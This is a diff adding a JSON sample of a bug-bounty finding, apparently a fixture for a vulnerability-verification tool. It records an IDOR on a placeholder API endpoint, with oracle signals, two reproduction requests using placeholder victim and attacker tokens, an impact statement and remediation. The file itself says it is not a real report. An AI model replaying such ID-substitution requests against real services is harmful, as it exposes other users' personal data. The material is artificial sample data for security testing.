@@ -1,0 +1,61 @@
+{
+  "id": "FIND-001",
+  "title": "IDOR in /api/v1/users/{id} - Arbitrary User Profile Access",
+  "severity": "high",
+  "type": "idor",
+  "status": "confirmed",
+  "tested_at": "2026-04-18",
+  "cvss_estimate": "7.5 (High)",
+  "target": {
+    "host": "api.example.com",
+    "endpoint": "/api/v1/users/{id}",
+    "method": "GET",
+    "program": "Sample Bug Bounty (架空)"
+  },
+  "hypothesis_id": "HYP-001",
+  "oracle_result": {
+    "verdict": "confirmed",
+    "vuln_type": "idor",
+    "matched_signals": [
+      {
+        "id": "signal-a",
+        "category": "required",
+        "value": true,
+        "evidence": "hash(attacker_cross_access.body) == hash(victim_baseline.body)"
+      },
+      {
+        "id": "signal-c",
+        "category": "required",
+        "value": true,
+        "evidence": "cross_status: status=200 in [200, 201, 204] | unauth_control: status=401 in [401, 403]"
+      }
+    ],
+    "false_positive_guards_passed": true,
+    "evaluated_at": "2026-04-18T00:05:00Z"
+  },
+  "reproduction": {
+    "account_a_id": "{VICTIM_USER_ID}",
+    "account_b_id": "{ATTACKER_USER_ID}",
+    "requests": [
+      {
+        "step": 1,
+        "description": "Baseline: Account A reads own profile",
+        "method": "GET",
+        "url": "/api/v1/users/{VICTIM_USER_ID}",
+        "headers": {"Authorization": "Bearer {VICTIM_TOKEN}"},
+        "expected": "200 + Account A profile"
+      },
+      {
+        "step": 2,
+        "description": "Exploit: Account B reads Account A's profile",
+        "method": "GET",
+        "url": "/api/v1/users/{VICTIM_USER_ID}",
+        "headers": {"Authorization": "Bearer {ATTACKER_TOKEN}"},
+        "expected": "200 + Account A profile (should be 403)"
+      }
+    ]
+  },
+  "impact": "Any authenticated user can retrieve any other user's profile data (email, name, etc.) by substituting the user ID in the path parameter. 100% enumerable via sequential IDs.",
+  "remediation": "Enforce authorization check: server must verify session.user_id == :id or session.role == 'admin' before returning the resource.",
+  "note": "This is a SAMPLE finding for example.com (RFC 2606 reserved domain). Not a real vulnerability report."
+}
